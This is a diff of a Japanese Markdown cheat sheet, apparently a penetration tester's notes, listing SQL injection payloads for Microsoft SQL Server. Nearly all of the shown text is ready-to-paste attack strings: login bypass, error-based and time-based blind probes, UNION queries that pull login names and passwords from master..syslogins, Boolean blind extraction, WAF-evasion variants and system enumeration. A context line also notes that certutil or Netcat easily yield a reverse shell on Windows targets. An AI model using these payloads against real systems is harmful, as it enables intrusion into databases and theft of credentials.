@@ -9,65 +9,74 @@
 攻撃対象が Windows サーバである場合
 → certutil や Netcat を使って容易にリバースシェルが作れる
 
+
+### 🔸【基本チェック（ロジックベース）】
 ```bash
-# 🔸【基本チェック（ロジックベース）】
 ' OR 1=1-- 
 ' OR '1'='1'-- 
 ') OR ('a'='a'-- 
 1 OR 1=1--  
+```
 
 ---
 
-# 🔸【エラーを誘発させるペイロード（エラーベース）】
+### 🔸【エラーを誘発させるペイロード（エラーベース）】
+```bash
 ' ORDER BY 100-- 
 ' AND CONVERT(INT, 'test') = 1-- 
 ' AND 1 = (SELECT 1/0)-- 
 ' AND 1 = (SELECT COUNT(*) FROM master.dbo.sysobjects)--  
-
+```
 ---
 
-# 🔸【時間遅延型ブラインドSQLi】
+### 🔸【時間遅延型ブラインドSQLi】
+```bash
 ' WAITFOR DELAY '0:0:5'-- 
 ' IF (1=1) WAITFOR DELAY '0:0:5'-- 
 1'; WAITFOR DELAY '0:0:5'-- 
 ' ; WAITFOR DELAY '00:00:05'--  
+```
 
 ---
 
-# 🔸【UNIONベースのテスト】
-
+### 🔸【UNIONベースのテスト】
+```bash
 ' UNION SELECT NULL-- 
 ' UNION SELECT NULL,NULL-- 
 ' UNION SELECT 1,@@version-- 
 ' UNION SELECT name, password FROM master..syslogins-- 
+```
 
 ---
 
-# 🔸【Booleanベース ブラインドSQLi】
-
+### 🔸【Booleanベース ブラインドSQLi】
+```bash
 ' AND 1=1-- 
 ' AND 1=2-- 
 ' AND ASCII(SUBSTRING((SELECT SYSTEM_USER),1,1))=83-- 
 ' AND EXISTS(SELECT * FROM master.dbo.sysdatabases)-- 
+```
 
 ---
 
-# 🔸【WAF・フィルタ回避用】
+### 🔸【WAF・フィルタ回避用】
+```bash
 '/**/OR/**/1=1-- 
 ' OR+1=1-- 
 ' OR 1=1/*comment*/-- 
 ' OR 1=1--+` 
+```
 
 ---
 
-# 🔸【MSSQL特有のシステム情報列挙】
+### 🔸【MSSQL特有のシステム情報列挙】
+```bash
 ' AND EXISTS(SELECT * FROM master..sysdatabases)-- 
 ' UNION SELECT name, dbid FROM master..sysdatabases-- 
 ' UNION SELECT name, loginname FROM master..syslogins-- 
 ' AND SYSTEM_USER='sa'--  
-
----
 ```
+---
 
 ## ✅ MSSQL特有のポイント
 
@@ -76,6 +85,8 @@
 - `master..syslogins` や `sysdatabases` などのシステムテーブルから情報取得を試みる。
     
 - `@@version`, `SYSTEM_USER`, `USER_NAME()` は環境情報を引き出すのに有効。
+---
+
 # 入力フォームがあった場合の一例
 
 ## 攻撃の流れ
